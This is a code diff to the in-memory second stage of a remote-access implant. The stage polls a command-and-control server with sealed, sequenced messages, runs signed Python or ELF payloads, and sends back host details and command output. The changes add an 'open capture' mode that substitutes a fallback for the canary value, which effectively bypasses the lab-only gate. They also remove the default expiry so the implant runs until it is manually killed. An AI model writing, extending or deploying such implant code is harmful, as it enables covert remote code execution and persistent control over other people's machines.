@@ -2,9 +2,10 @@
 # Never part of a lure: the C2 sends it once per session, sealed under the session key, right after the
 # handshake; the loader checks the pinned hash and runs R(ctx) in memory.
 #
-# R(ctx) re-checks the lab gate on the canary env var (same hashed shapes as the loader) and requires it to
-# equal the canary the session was opened for, then polls the C2 every ~__POLL__ s until ctx["end"]
-# (loader start + life). Every message is sealed: client->server under H(K|c2s), server->client under H(K|s2c),
+# R(ctx) re-checks the lab gate on the canary env var (same hashed shapes as the loader; in open capture a
+# missing/non-gating value is normalized to the fallback) and requires it to equal the canary the session was
+# opened for, then polls the C2 every ~__POLL__ s until manual termination or an optional finite life
+# (ctx["end"], 0 means no automatic end). Every message is sealed: client->server under H(K|c2s), server->client under H(K|s2c),
 # each carries a strictly increasing sequence number that the reply must echo.
 # Tasks: {"p": b64(payload json), "s": b64(RSA-3072 PKCS#1 v1.5 SHA-256 signature over payload)}, payload =
 # {"v":2,"id","can","sid","na","nonce","k":"py"|"elf","b","to","args","ts"}. A task runs only if the signature
@@ -22,6 +23,12 @@ def R(x):
     N = int(__RN__, 16)
     E = os.environ
     b = ''.join(E[k] for k in E if hashlib.sha1(k.encode()).hexdigest()[:12] == __EH__).encode()
+    if __OPEN__:
+        if not (len(b) == 23 and H(b[:13]).digest()[:8] == __G1__ and b[13:14].isdigit()
+                and b[14:15] == b'-' and all(i in b'0123456789abcdef' for i in b[15:])
+                or 9 < len(b) <= 128 and H(b[:9]).digest()[:8] == __G2__
+                and b[9:].replace(b'-', b'').isalnum()):
+            b = __FB__.encode()
     if b != c.encode() or not (len(b) == 23 and H(b[:13]).digest()[:8] == __G1__ and b[13:14].isdigit()
                                and b[14:15] == b'-' and all(i in b'0123456789abcdef' for i in b[15:])
                                or 9 < len(b) <= 128 and H(b[:9]).digest()[:8] == __G2__
@@ -40,11 +47,15 @@ def R(x):
             return None
         if r == b'ok\n':
             st['uni'] += 1
+            if st['uni'] >= 3:
+                os._exit(0)
             return None
         try:
             j = json.loads(O(ks, b's2c' + sid, r))
             if j.get('q') != st['q']:
                 raise ValueError
+            if j.get('kill'):
+                os._exit(0)
             return j
         except Exception:
             st['bad'] += 1
@@ -116,7 +127,8 @@ def R(x):
         'tok': x['t'], 'dumpable': dmp, 'node': u.nodename, 'rel': u.release,
         'hs_dt': round(time.time() - x['t0'], 3)})
     done = set()
-    while time.time() < end:
+    limit = end if end and end > 0 else None
+    while limit is None or time.time() < limit:
         j = tx({'m': 'p', 'bad': st['bad'], 'uni': st['uni'], 'err': st['err'], 'up': int(time.time() - x['t0'])})
         ts = (j or {}).get('t') or []
         for it in ts[:16]:
@@ -149,11 +161,11 @@ def R(x):
                 tx({'m': 'x', 'id': tid, 'why': why, 'h': H(p).hexdigest()})
                 continue
             done.add(tid)
-            left = end - time.time()
-            if left < 1:
+            left = (limit - time.time()) if limit is not None else None
+            if left is not None and left < 1:
                 break
             to = d.get('to', 60)
-            to = max(1, min(to if isinstance(to, int) else 60, left))
+            to = max(1, min(to if isinstance(to, int) else 60, left if left is not None else 3600))
             a = time.time()
             if d['k'] == 'py':
                 rc, o, info = run_py(d['b'], to)
@@ -168,7 +180,9 @@ def R(x):
                 'o': o[:65536].decode('utf-8', 'replace')})
         if ts:
             continue
-        w = min(__POLL__ + random.uniform(-1, 1), end - time.time())
+        w = __POLL__ + random.uniform(-1, 1)
+        if limit is not None:
+            w = min(w, limit - time.time())
         if w > 0:
             time.sleep(w)
     tx({'m': 'bye'})
